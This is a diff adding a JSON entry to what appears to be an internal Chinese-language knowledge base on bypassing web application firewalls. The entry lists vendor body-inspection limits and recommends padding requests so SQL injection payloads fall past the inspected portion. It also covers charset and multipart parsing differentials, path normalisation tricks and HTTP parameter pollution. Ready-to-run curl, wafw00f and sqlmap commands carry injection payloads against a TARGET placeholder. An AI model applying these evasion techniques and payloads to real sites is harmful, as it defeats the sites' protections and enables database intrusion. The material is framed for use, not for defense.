@@ -1,0 +1,29 @@
+{
+  "id": "kb038",
+  "title": "WAF 检测边界：请求体上限、解析差异与白名单路径（绕过判据）",
+  "description": "需要判断某个 WAF 的检测边界在哪、payload 该放在哪个位置才能不被看到，或复核一次拦截是不是因为体量/解析差异时查这条",
+  "detail": "先定边界再谈变形。各厂商对请求体的检测上限不同：AWS WAF 经 ALB 为 8KB、经 CloudFront 16KB，Google Cloud Armor 8KB，阿里云 64KB，Cloudflare 免费与 Pro 128KB、企业版全量，Azure WAF v2 128KB（可配到 2MB）。超过上限的部分不检测直接放行，所以把 payload 放到填充之后是最省事的通用手法：填充 8KB 至 128KB 无意义数据，真实参数放尾部，AWS 与 GCP 环境优先试。其次看解析差异：WAF 与后端对同一请求的解析不一致就会漏检。可试的差异点有——Content-Type 带非标准 charset（如 ibm037，WAF 不支持该字符集直接放行而后端解码执行）、multipart boundary 加引号或附带 charset、同时声明两个 Content-Type、把 payload 放进参数名而非参数值（多数 WAF 只查值）。再次是路径与重复参数：/api//v1、/api/./v1 这类规范化差异，以及 /admin/../api/vuln 借白名单前缀；同名参数多次出现时前端逐个检测、后端按语言语义拼接（ASP.NET 拼接全部、PHP 取最后一个），这是最稳的一类。检测顺序固定：先指纹识别 WAF，再逐字符确认被拦关键词，再测编码接受度，最后组合。填充绕过会让请求体积变大，对有限速的目标要算清请求预算。",
+  "commands": [
+    "wafw00f https://TARGET",
+    "curl -sS -o /dev/null -w '%{http_code} %{size_upload}\\n' -X POST https://TARGET/ -d \"padding=$(head -c 8192 /dev/zero | tr '\\0' A)&id=1' UNION SELECT 1,2,3--\"",
+    "curl -sS -H 'Content-Type: application/x-www-form-urlencoded; charset=ibm037' --data-binary @payload.txt https://TARGET/ -o /dev/null -w '%{http_code}\\n'",
+    "curl -sS 'https://TARGET/search?q=safe&q=%27%20OR%201%3D1--' -o /dev/null -w '%{http_code}\\n'",
+    "sqlmap -u 'https://TARGET/item?id=1' --tamper=space2comment,randomcase,charencode --batch --level=3"
+  ],
+  "tags": [
+    "waf",
+    "bypass",
+    "padding",
+    "content-type",
+    "hpp",
+    "解析差异",
+    "白名单"
+  ],
+  "source": "内部 WAF 绕过知识库（2026-05 进化版）",
+  "source_refs": [
+    "KB_WAF_Bypass_Evolution.md 第 2、9、13、15 章",
+    "nowafpls（Assetnote）",
+    "WAFFLED（ACSAC 2025）"
+  ],
+  "applicability": "适用于 HTTP 层的通用 WAF 与云 WAF；对已做完整 body 检测且限速严格的目标收益下降，需改走协议层或解析差异路径"
+}
